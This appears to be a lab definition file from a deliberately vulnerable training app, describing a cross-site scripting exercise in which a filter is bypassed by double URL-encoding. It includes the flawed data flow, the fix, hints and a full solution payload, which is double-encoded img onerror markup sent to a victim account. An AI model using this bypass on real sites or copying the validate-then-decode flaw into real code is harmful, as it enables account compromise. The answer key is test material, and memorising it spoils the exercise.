@@ -1,0 +1,76 @@
+id: filter-double-decode
+order: 22
+title: Double decoding after validation in discussion highlights
+category: filter-bypass
+difficulty: advanced
+summary: The highlight banner strips markup characters and then URL-decodes the value a second time.
+description: |
+  Links in the e-mail digest open a discussion with matching replies highlighted:
+  `/discussions/2?highlight=async`. The banner strips `< > " '` to stay safe. Because
+  digest links used to be double-encoded, the value is decoded once more afterwards.
+
+  Deliver a highlight link to **Priya Shah** that runs script.
+application:
+  feature: Discussions — highlight banner
+  route: /discussions/[threadId]
+  method: GET
+vulnerable_input:
+  source: URL query parameter
+  name: highlight
+output_context: HTML element content (inside <mark> in the banner)
+sink: highlightBannerHtml() output rendered with <%- highlightHtml %>
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-174
+      name: Double Decoding of the Same Data
+    - id: CWE-179
+      name: Incorrect Behavior Order — Early Validation
+learning_objectives:
+  - Identify validation that happens before the final decoding step.
+  - Craft double-encoded input (%253C → %3C → <).
+prerequisites:
+  - URL percent-encoding.
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya loads the /discussions/<id> link you sent.
+  marker: dialog
+  delivery: url
+  victim: priya.shah
+  url_pattern: ^/discussions/\d+$
+  route_pattern: ^/discussions/\d+$
+  victim_steps:
+    - login: victim
+    - goto: '{{deliveredUrl}}'
+    - wait: 1200
+reset:
+  procedure: Select "Reset lab" (or ./nexa-lab reset filter-double-decode).
+  control_api: 'POST /control/activate {"labId": "filter-double-decode", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/routes/discussions.js
+    - services/app/src/views/discussions/show.ejs
+  region: lab:filter-double-decode
+  vulnerable: "raw.replace(/[<>\"']/g, '') → decodeURIComponent() → interpolated into HTML."
+  secure: Decode once (Express already did) and HTML-encode at output.
+  secure_reference: services/app/src/routes/discussions.js (#region lab:filter-double-decode)
+  data_flow:
+    - 'Source: req.query.highlight (decoded once by Express)'
+    - 'Validation: strip < > " '''
+    - 'Transfer: decodeURIComponent() — second decode'
+    - 'Sink: <div class="alert"><%- highlightHtml %></div>'
+  root_cause: Validation ran on a different representation of the data than the one finally used.
+  remediation: Canonicalise first, decode exactly once, then validate; and always encode at output.
+hints:
+  - Try highlight=a%253Cb. What appears in the banner?
+  - How many times is the value decoded between the URL and the page?
+solution:
+  payload: '%253Cimg%2520src%253Dx%2520onerror%253Dalert(document.domain)%253E'
+  walkthrough: |
+    1. `?highlight=%3Cb%3E` → `<b>` is stripped.
+    2. `?highlight=%253Cb%253E` → the server sees `%3Cb%3E` (no angle brackets, passes the filter), then decodes it to `<b>`.
+    3. Deliver `http://localhost:8280/discussions/2?highlight=%253Cimg%2520src%253Dx%2520onerror%253Dalert(document.domain)%253E`.
+regression:
+  deliver: /discussions/2?highlight=%253Cimg%2520src%253Dx%2520onerror%253Dalert(document.domain)%253E
